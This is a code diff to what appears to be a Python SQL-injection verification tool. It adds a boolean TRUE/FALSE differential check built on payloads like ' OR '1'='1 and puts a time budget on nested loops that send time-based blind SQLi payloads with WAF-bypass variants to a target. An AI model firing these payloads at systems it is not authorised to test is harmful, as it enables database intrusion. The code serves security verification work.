@@ -212,6 +212,35 @@ def _check_dsl_filter_sqli(
         "dsl_injection_status": r_inj.status_code, "dsl_injection_body": (r_inj.text or "")[:300],
         "verified": bool(ctrl_clean and inj_db_err),
     }
+    # A raw DB error alone proves the literal reaches SQL unescaped, but it's not yet
+    # concrete impact -- try to show real attacker CONTROL over the query's outcome too
+    # (same bar as an RCE verifier printing whoami/id, not just "the server behaved
+    # differently"): a syntactically-valid TRUE condition vs an equally-valid FALSE one,
+    # both closing the DSL's own literal, should flip between a normal 200 and a DB
+    # error/empty result if the attacker's boolean logic is really reaching the SQL
+    # layer. Supplementary -- doesn't gate `verified` (error-based alone is already a
+    # recognized SQLi signal elsewhere in this codebase), but strengthens the evidence
+    # with something closer to real demonstrated control when it works.
+    if evidence["verified"]:
+        try:
+            true_frag = build_filter(field, f"{probe}' OR '1'='1")
+            false_frag = build_filter(field, f"{probe}' OR '1'='2")
+            true_url = base_url + endpoint + sep + true_frag
+            false_url = base_url + endpoint + ("&" if "?" in (base_url + endpoint) else "?") + false_frag
+            r_true = _http_request(http_method.upper(), true_url, headers=headers or {}, timeout=15)
+            r_false = _http_request(http_method.upper(), false_url, headers=headers or {}, timeout=15)
+            evidence["dsl_boolean_true_url"] = true_url
+            evidence["dsl_boolean_true_status"] = r_true.status_code
+            evidence["dsl_boolean_false_url"] = false_url
+            evidence["dsl_boolean_false_status"] = r_false.status_code
+            if (r_true.status_code, len(r_true.text or "")) != (r_false.status_code, len(r_false.text or "")):
+                evidence["dsl_boolean_differential"] = True
+                step("  dsl-sqli: diferencial booleano TRUE/FALSE confirmado -- control real "
+                     "sobre el resultado de la consulta, no solo un error de sintaxis")
+            else:
+                evidence["dsl_boolean_differential"] = False
+        except Exception as _bool_e:
+            step(f"  dsl-sqli: no se pudo probar el diferencial booleano: {_bool_e}")
     if evidence["verified"]:
         step(f"  dsl-sqli: VERIFICADO — literal entre comillas en '{field}' rompe el SQL")
     else:
@@ -5744,6 +5773,7 @@ def verify_generic_sqli_blind(
     sola evaluacion por consulta, no por fila (ver _sqli_sleep_clause)."""
     step = on_step or (lambda _m: None)
     res = WpVerifyResult()
+    _fn_t0 = time.time()
     if not _docker_daemon_ok():
         res.available = False
         res.detail = "sin daemon Docker alcanzable"
@@ -6326,20 +6356,30 @@ def verify_generic_sqli_blind(
             try:
                 from .payload_kb import load_sqli_waf_bypass_variants as _sqli_waf_bypass
                 _waf_bypass_tried = False
+                # Each candidate costs 2 real SLEEP(4)-shaped requests (~8s of actual wall
+                # time even on a non-match, since the server still has to receive/parse/
+                # respond) and this is 5 nested loops (expr x bypass-variant x context x
+                # boolean-op x comment) -- found live against a real Django target: this
+                # ran for 10+ minutes past the caller's budget_s with NO check against it
+                # anywhere in the loop, burning the whole investigation's time budget on
+                # one fallback technique while never reaching any other verification path.
+                _waf_deadline = _fn_t0 + budget_s
                 for _base_sleep_expr in _SQLI_SLEEP_EXPRS:
-                    if found:
+                    if found or time.time() >= _waf_deadline:
                         break
                     for _bypass_expr in _sqli_waf_bypass(_base_sleep_expr):
-                        if found:
+                        if found or time.time() >= _waf_deadline:
                             break
                         for ctx in _SQLI_CONTEXTS:
-                            if found:
+                            if found or time.time() >= _waf_deadline:
                                 break
                             for op in _SQLI_BOOLEAN_OPS:
-                                if found:
+                                if found or time.time() >= _waf_deadline:
                                     break
                                 _waf_clause = _sqli_sleep_clause(op, _bypass_expr)
                                 for cm in _SQLI_COMMENTS:
+                                    if time.time() >= _waf_deadline:
+                                        break
                                     _waf_pl = f"{orig_value}{ctx} {op} {_waf_clause}{cm}"
                                     _waf_bypass_tried = True
                                     step(f"WAF bypass: {sqli_param}={_waf_pl!r}...")
@@ -6361,7 +6401,12 @@ def verify_generic_sqli_blind(
                                              f"-- filtro WAF evadido con variante de encoding.")
                                         break
                 if not found and _waf_bypass_tried:
-                    step("WAF bypass SLEEP: ninguna variante produjo retraso consistente.")
+                    if time.time() >= _waf_deadline:
+                        step("WAF bypass SLEEP: presupuesto de tiempo agotado antes de agotar "
+                             "todas las variantes -- ninguna de las probadas produjo retraso "
+                             "consistente.")
+                    else:
+                        step("WAF bypass SLEEP: ninguna variante produjo retraso consistente.")
             except ImportError:
                 pass
 
